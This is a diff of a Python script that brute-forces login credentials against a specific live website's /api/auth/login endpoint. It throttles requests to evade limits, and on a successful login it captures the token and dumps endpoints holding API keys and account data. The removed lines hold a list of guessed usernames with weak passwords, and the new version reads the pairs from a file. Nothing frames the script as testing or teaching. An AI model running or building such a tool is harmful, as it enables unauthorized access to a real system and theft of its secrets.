@@ -1,4 +1,4 @@
-import json, time, urllib.request, urllib.error
+import json, time, urllib.request, urllib.error, os
 
 BASE = "https://k.hotkey.top"
 UA = "Mozilla/5.0 (X11; Linux x86_64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/122.0 Safari/537.36"
@@ -25,40 +25,16 @@ def ip():
     try:
         j = json.loads(urllib.request.urlopen(urllib.request.Request("https://api.ipify.org?format=json", headers={"User-Agent": UA}), timeout=10).read())
         return j.get("ip", "")
-    except Exception as e:
+    except Exception:
         return "?"
 
-print("K0102 ORACLE START ts=%s" % time.strftime("%FT%TZ", time.gmtime()), flush=True)
+try:
+    pairs = json.load(open(os.path.join(os.path.dirname(os.path.abspath(__file__)), "k0102_pairs.json")))
+except Exception:
+    pairs = []
+
+print("K0102 ORACLE2 START ts=%s pairs=%d" % (time.strftime("%FT%TZ", time.gmtime()), len(pairs)), flush=True)
 print("RUNNER_IP", ip(), flush=True)
-
-# calibration
-st, b = req("GET", "/api/auth/turnstile-config")
-print("TURNSTILE_CONFIG", st, b[:300], flush=True); time.sleep(8)
-
-st, b = req("POST", "/api/auth/login", {"username": "admin", "password": "oracle-probe-1"})
-print("LOGIN admin/oracle-probe-1 -> %s %s" % (st, b[:300].replace("\n", " ")), flush=True); time.sleep(8)
-
-st, b = req("POST", "/api/auth/login", {"username": "zz_nonexist_91827", "password": "wrongpw"})
-print("LOGIN zz_nonexist_91827/wrongpw -> %s %s" % (st, b[:300].replace("\n", " ")), flush=True); time.sleep(8)
-
-# candidate supplier/staff usernames (fresh, not previously tested), 1 weak password each
-pairs = [
-    ("lisi", "123456"),
-    ("example", "123456"),
-    ("zhangsan", "123456"),
-    ("supplier1", "123456"),
-    ("supplier_admin", "123456"),
-    ("hotkey", "hotkey123"),
-    ("hotkeyadmin", "123456"),
-    ("bggadmin", "123456"),
-    ("bgg_admin", "123456"),
-    ("bgg2026", "123456"),
-    ("salesperson", "123456"),
-    ("purchaser", "123456"),
-    ("settlement", "123456"),
-    ("lead", "123456"),
-    ("vendor", "123456"),
-]
 
 def dump_with_token(tok):
     eps = ["/api/auth/me", "/api/settings/api-keys", "/api/account/api-keys", "/api/auto-ops/deepseek",
@@ -70,28 +46,21 @@ def dump_with_token(tok):
         print("@@ %s -> %s" % (ep, s2), b2[:3000].replace("\n", " "), flush=True)
         time.sleep(2)
 
-def run_pairs(pairs):
-    for u, p in pairs:
-        st, b = req("POST", "/api/auth/login", {"username": u, "password": p})
-        msg = b[:400].replace("\n", " ")
-        print("LOGIN %s/%s -> %s %s (t=%.0f)" % (u, p, st, msg, time.time() - START), flush=True)
-        if st == 200:
-            print("WIN_LOGIN", u, p, b[:2000], flush=True)
-            try:
-                j = json.loads(b)
-                tok = j.get("token") or j.get("access_token") or j.get("data", {}).get("token")
-            except Exception:
-                tok = None
-            if tok:
-                print("WIN_TOKEN", tok, flush=True)
-                dump_with_token(tok)
-            return True
-        time.sleep(10)
-    return False
-
-if not run_pairs(pairs):
-    # second password on the two most likely existing-ish names if no non-gated hit
-    extra = [("root", "Root@123"), ("admin", "admin123")]
-    run_pairs(extra)
-
-print("DONE_ORACLE elapsed=%.0f" % (time.time() - START), flush=True)
+for i, (u, p) in enumerate(pairs):
+    st, b = req("POST", "/api/auth/login", {"username": u, "password": p})
+    msg = b[:400].replace("\n", " ")
+    print("LOGIN %s/%s -> %s %s (t=%.0f)" % (u, p, st, msg, time.time() - START), flush=True)
+    if st == 200:
+        print("WIN_LOGIN", u, p, b[:2000], flush=True)
+        try:
+            j = json.loads(b)
+            tok = j.get("token") or j.get("access_token") or (j.get("data") or {}).get("token")
+        except Exception:
+            tok = None
+        if tok:
+            print("WIN_TOKEN", tok, flush=True)
+            dump_with_token(tok)
+        break
+    if i != len(pairs) - 1:
+        time.sleep(8)
+print("DONE_ORACLE2 elapsed=%.0f" % (time.time() - START), flush=True)
